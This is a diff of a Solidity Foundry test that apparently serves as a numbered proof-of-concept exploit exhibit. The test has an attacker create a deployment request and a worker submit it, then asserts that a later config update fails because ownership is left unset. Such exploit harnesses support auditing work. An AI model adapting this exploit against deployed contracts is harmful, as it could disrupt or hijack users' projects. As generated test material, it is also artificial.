@@ -1,58 +1,96 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-import "./ExhibitHarness.sol";
 
-contract Exploit_293_L10_r1 is ExhibitHarness {
-    address internal userA;
-    address internal attackerB;
-    bytes32 internal constant P1 = keccak256("project-one");
-    bytes32 internal constant P2 = keccak256("project-two");
-    string internal constant PROPOSAL = "proposal";
-    string internal constant URL = "https://example.com";
+import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
+
+contract Exploit_293_L04_r2 is ExhibitHarness {
+    address constant WORKER = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
+    bytes32 constant PROJECT_ID_1 = bytes32(uint256(1));
+    bytes32 constant PROJECT_ID_2 = bytes32(uint256(2));
+    uint256 constant VICTIM_PK = 0xA11CE;
+
+    address victim;
+    address attacker;
 
     function exploit() internal override {
-        userA = vm.addr(0xA11CE1);
-        attackerB = vm.addr(0xB0B);
-        _attacker(attackerB);
+        victim = vm.addr(VICTIM_PK);
+        attacker = address(0xB0B);
+
+        mockToken.mint(victim, 1000);
+        mockToken.mint(attacker, 1000);
+
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
         _impact("token_decimals", 18);
 
+        _setup();
+
+        bool okBefore = _beforeProbe();
+        assertTrue(okBefore, "before probe failed");
+
+        bytes32 req2 = _attack();
+
+        bool okAfter = _afterProbe(req2);
+        assertFalse(okAfter, "after probe should fail (ownership unset)");
+    }
+
+    function _setup() private {
         blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
+        blueprint.setCreateAgentTokenCost(address(mockToken), 1);
         blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 0);
 
-        (bytes32 p1, bytes32 r1) = _createOwnedRequest();
-        (bytes32 p2, bytes32 r2) = _createVulnerableRequest();
-
-        bytes memory data1 = abi.encodeWithSelector(
-            blueprint.updateWorkerDeploymentConfig.selector, address(mockToken), p1, r1, "config-one"
-        );
-        vm.prank(userA);
-        bool okBefore = _probe("updateConfig", address(blueprint), data1);
-        assertTrue(okBefore, "baseline update should succeed");
-
-        // attacker B picks up the vulnerable request (state-changing call between probes)
-        vm.prank(attackerB);
-        blueprint.submitDeploymentRequest(p2, r2);
-
-        bytes memory data2 = abi.encodeWithSelector(
-            blueprint.updateWorkerDeploymentConfig.selector, address(mockToken), p2, r2, "config-two"
-        );
-        vm.prank(userA);
-        bool okAfter = _probe("updateConfig", address(blueprint), data2);
-        assertFalse(okAfter, "creator update should fail because deploymentOwners is unset");
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), 1000);
+        vm.prank(attacker);
+        mockToken.approve(address(blueprint), 1000);
     }
 
-    function _createOwnedRequest() private returns (bytes32 projectId, bytes32 requestID) {
-        projectId = P1;
-        vm.prank(userA);
-        requestID = blueprint.createAgentWithToken(projectId, PROPOSAL, address(0), URL, address(mockToken));
-        vm.prank(attackerB);
-        blueprint.submitDeploymentRequest(projectId, requestID);
+    function _beforeProbe() private returns (bool) {
+        vm.prank(victim);
+        bytes32 req1 = blueprint.createAgentWithToken(
+            PROJECT_ID_1, "proposal1", WORKER, "url1", address(mockToken)
+        );
+
+        bytes memory data = abi.encodeWithSelector(
+            bytes4(keccak256("updateWorkerDeploymentConfig(address,bytes32,bytes32,string)")),
+            address(mockToken),
+            PROJECT_ID_1,
+            req1,
+            "newConfig1"
+        );
+
+        vm.startPrank(victim);
+        bool ok = _probe("updateConfig", address(blueprint), data);
+        vm.stopPrank();
+        return ok;
     }
 
-    function _createVulnerableRequest() private returns (bytes32 projectId, bytes32 requestID) {
-        projectId = P2;
-        vm.prank(userA);
-        requestID = blueprint.createProjectIDAndDeploymentRequest(projectId, PROPOSAL, URL);
+    function _attack() private returns (bytes32) {
+        vm.prank(attacker);
+        bytes32 req2 = blueprint.createProjectIDAndDeploymentRequest(
+            PROJECT_ID_2, "proposal2", "url2"
+        );
+
+        vm.prank(WORKER);
+        blueprint.submitDeploymentRequest(PROJECT_ID_2, req2);
+
+        return req2;
+    }
+
+    function _afterProbe(bytes32 req2) private returns (bool) {
+        bytes memory data = abi.encodeWithSelector(
+            bytes4(keccak256("updateWorkerDeploymentConfig(address,bytes32,bytes32,string)")),
+            address(mockToken),
+            PROJECT_ID_2,
+            req2,
+            "newConfig2"
+        );
+
+        vm.startPrank(attacker);
+        bool ok = _probe("updateConfig", address(blueprint), data);
+        vm.stopPrank();
+        return ok;
     }
 }
